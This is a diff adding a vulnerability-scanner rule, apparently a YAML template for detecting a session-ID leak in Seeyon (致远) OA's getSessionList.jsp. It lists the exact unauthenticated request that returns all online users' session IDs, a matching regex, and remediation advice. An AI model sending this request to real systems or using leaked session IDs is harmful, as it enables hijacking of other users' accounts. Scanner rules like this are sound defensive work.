@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-seeyon-getsessionlist-leak
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/yyoa/ext/https/getSessionList.jsp?cmd=getAll"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "cmd=getAll 返回当前所有在线用户的 SessionID XML 列表"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      <Session[^L]
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: '8.6'
+Fingerprint: 致远OA
+Lang:
+  - java
+Tags:
+  - info-leak
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远OA getSessionList.jsp Session 泄漏漏洞
+    Description: |
+      致远 OA（含用友 U8-OA 同源文件）/yyoa/ext/https/getSessionList.jsp 在 cmd=getAll 时返回所有在线用户的 SessionID，可被用于任意用户登录。
+      判定依据：响应为 XML，包含 <Session> 元素（无会话时的兜底响应只有 <SessionList> 空壳，用 <Session[^L] 正则排除该空壳，降低误报）。
+      已知边界：目标无在线会话时不会命中。
+    Solution: |
+      删除 getSessionList.jsp 或增加鉴权；升级官方补丁。
+  en:
+    Name: Seeyon OA getSessionList.jsp Session Leak
+    Description: |
+      getSessionList.jsp with cmd=getAll returns SessionIDs of all online users, enabling arbitrary user login. Detection: the XML response contains <Session> elements; the empty fallback only has <SessionList>, which the regex <Session[^L] excludes.
+      Known limits: no hit when no session exists.
+    Solution: |
+      Remove getSessionList.jsp or add authentication.
